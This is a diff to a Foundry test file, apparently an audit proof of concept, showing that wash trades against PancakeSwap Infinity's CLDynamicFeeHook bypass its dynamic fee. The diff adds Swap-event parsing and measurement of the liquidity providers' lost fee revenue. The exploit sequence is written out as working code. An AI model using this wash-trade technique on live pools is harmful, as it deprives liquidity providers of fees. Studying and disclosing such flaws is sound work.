@@ -2,6 +2,7 @@
 pragma solidity ^0.8.24;
 
 import {Test, console2} from "forge-std/Test.sol";
+import {Vm} from "forge-std/Vm.sol";
 
 // ---------------------------------------------------------------------------
 // PancakeSwap Infinity CLDynamicFeeHook -- END-TO-END ATTACK PoC
@@ -283,6 +284,7 @@ contract EwvwapAttackTest is Test {
         uint256 informedAmount = 5_000e18;
 
         uint256 usdcBeforeA = IERC20(USDC).balanceOf(attacker);
+        vm.recordLogs();
         vm.prank(attacker);
         router.swap(key, SwapParams({
             zeroForOne:        true,
@@ -291,8 +293,15 @@ contract EwvwapAttackTest is Test {
         }));
         uint256 receivedA = IERC20(USDC).balanceOf(attacker) - usdcBeforeA;
 
+        (int128 amount0A, int128 amount1A, uint24 feeA) = _parseSwapEvent(vm.getRecordedLogs());
+        uint256 feeCollectedA = _calculateFeeFromSwap(amount0A, amount1A, feeA, true); // zeroForOne=true
+
         console2.log("\n=== PATH A: 5K USDT sell, NO wash trades ===");
         console2.log("USDC received:", receivedA);
+        console2.log("Swap amount0 (USDT):", amount0A);
+        console2.log("Swap amount1 (USDC):", amount1A);
+        console2.log("Fee rate from event:", feeA);
+        console2.log("Fee collected by pool (USDT):", feeCollectedA);
 
         // REVERT to snapshot, enter PATH B
         vm.revertTo(snap);
@@ -300,11 +309,13 @@ contract EwvwapAttackTest is Test {
         // PATH B: 12 wash trades THEN the same informed swap
         // Wash trades converge ewVWAP -> current price -> early-exit fires
 
-        // Measure wash trade cost
+        // Measure wash trade cost and collect fees from events
         uint256 usdt_pre = IERC20(USDT).balanceOf(attacker);
         uint256 usdc_pre = IERC20(USDC).balanceOf(attacker);
 
+        vm.recordLogs();
         _executeWashTrades(6); // 6 round-trips = 12 swaps
+        (uint256 feeWashUSDT, uint256 feeWashUSDC) = _sumFeesFromSwapLogs(vm.getRecordedLogs());
 
         uint256 usdt_post = IERC20(USDT).balanceOf(attacker);
         uint256 usdc_post = IERC20(USDC).balanceOf(attacker);
@@ -312,6 +323,7 @@ contract EwvwapAttackTest is Test {
         (, , uint256 ewvwapAfterWash) = ICLDynamicFeeHook(HOOK).poolEWVWAPParams(poolId);
 
         uint256 usdcBeforeB = IERC20(USDC).balanceOf(attacker);
+        vm.recordLogs();
         vm.prank(attacker);
         router.swap(key, SwapParams({
             zeroForOne:        true,
@@ -320,8 +332,17 @@ contract EwvwapAttackTest is Test {
         }));
         uint256 receivedB = IERC20(USDC).balanceOf(attacker) - usdcBeforeB;
 
+        (int128 amount0B, int128 amount1B, uint24 feeB) = _parseSwapEvent(vm.getRecordedLogs());
+        uint256 feeCollectedB = _calculateFeeFromSwap(amount0B, amount1B, feeB, true); // zeroForOne=true
+
         console2.log("\n=== PATH B: 12 wash trades, THEN 5K USDT sell ===");
         console2.log("USDC received:", receivedB);
+        console2.log("Swap amount0 (USDT):", amount0B);
+        console2.log("Swap amount1 (USDC):", amount1B);
+        console2.log("Fee rate from event:", feeB);
+        console2.log("Fee collected by pool on informed swap (USDT):", feeCollectedB);
+        console2.log("Fee from 12 wash trades (USDT):", feeWashUSDT);
+        console2.log("Fee from 12 wash trades (USDC):", feeWashUSDC);
 
         // ALL RESULTS -- every number measured from actual swap execution
         console2.log("\n========== MEASURED RESULTS ==========");
@@ -338,8 +359,19 @@ contract EwvwapAttackTest is Test {
         console2.log("Wash cost USDT delta:       ", washDeltaUSDT);
         console2.log("Wash cost USDC delta:       ", washDeltaUSDC);
 
+        console2.log("\n========== FEE COMPARISON (from Swap events) ==========");
+        console2.log("PATH A fee collected (USDT):", feeCollectedA);
+        console2.log("PATH B informed swap fee (USDT):", feeCollectedB);
+        int256 feeDiff = int256(feeCollectedA) - int256(feeCollectedB);
+        console2.log("Fee difference (A - B) (USDT):", feeDiff);
+        if (feeCollectedA > 0) {
+            uint256 lostPercentage = uint256(feeDiff) * 100 / feeCollectedA;
+            console2.log("LP lost revenue (% reduction):", lostPercentage);
+        }
+        console2.log("PATH B total fee (wash): USDT", feeWashUSDT, "+ USDC", feeWashUSDC);
+
         assertTrue(receivedB > receivedA, "PATH B must receive more than PATH A");
-        console2.log("CONFIRMED: wash trades BYPASS dynamic fee");
+        console2.log("\nCONFIRMED: wash trades BYPASS dynamic fee");
     }
 
     // ===== ewVWAP updates per-swap (not per-block) =====
@@ -462,6 +494,65 @@ contract EwvwapAttackTest is Test {
                 amountSpecified: -int256(washSize),
                 sqrtPriceLimitX96: MAX_SQRT - 1
             }));
+        }
+    }
+
+    // Parse first Swap event from logs
+    // event Swap(PoolId indexed id, address indexed sender, int128 amount0, int128 amount1,
+    //            uint160 sqrtPriceX96, uint128 liquidity, int24 tick, uint24 fee, uint16 protocolFee)
+    function _parseSwapEvent(Vm.Log[] memory logs) internal pure returns (int128 amount0, int128 amount1, uint24 fee) {
+        bytes32 swapSig = keccak256("Swap(bytes32,address,int128,int128,uint160,uint128,int24,uint24,uint16)");
+        for (uint256 i = 0; i < logs.length; i++) {
+            if (logs[i].topics[0] == swapSig) {
+                bytes memory data = logs[i].data;
+                assembly {
+                    amount0 := mload(add(data, 32))
+                    amount1 := mload(add(data, 64))
+                    fee := mload(add(data, 192))
+                }
+                return (amount0, amount1, fee);
+            }
+        }
+        revert("Swap event not found");
+    }
+
+    // Sum fees from all Swap events (for wash trades: some in token0, some in token1)
+    function _sumFeesFromSwapLogs(Vm.Log[] memory logs)
+        internal pure returns (uint256 totalFeeToken0, uint256 totalFeeToken1)
+    {
+        bytes32 swapSig = keccak256("Swap(bytes32,address,int128,int128,uint160,uint128,int24,uint24,uint16)");
+        for (uint256 i = 0; i < logs.length; i++) {
+            if (logs[i].topics[0] == swapSig) {
+                bytes memory data = logs[i].data;
+                int128 amount0;
+                int128 amount1;
+                uint24 feeRate;
+                assembly {
+                    amount0 := mload(add(data, 32))
+                    amount1 := mload(add(data, 64))
+                    feeRate := mload(add(data, 192))
+                }
+                if (amount0 < 0) {
+                    totalFeeToken0 += _calculateFeeFromSwap(amount0, amount1, feeRate, true);
+                } else {
+                    totalFeeToken1 += _calculateFeeFromSwap(amount0, amount1, feeRate, false);
+                }
+            }
+        }
+    }
+
+    // Fee = amountIn * feeRate / (1_000_000 + feeRate). zeroForOne=true => input is token0 (amount0 < 0).
+    function _calculateFeeFromSwap(int128 amount0, int128 amount1, uint24 feeRate, bool zeroForOne)
+        internal pure returns (uint256)
+    {
+        if (zeroForOne) {
+            require(amount0 < 0, "Invalid amount0 for zeroForOne");
+            uint256 amountIn = uint256(uint128(-amount0));
+            return amountIn * uint256(feeRate) / (1_000_000 + uint256(feeRate));
+        } else {
+            require(amount1 < 0, "Invalid amount1 for !zeroForOne");
+            uint256 amountIn = uint256(uint128(-amount1));
+            return amountIn * uint256(feeRate) / (1_000_000 + uint256(feeRate));
         }
     }
 }
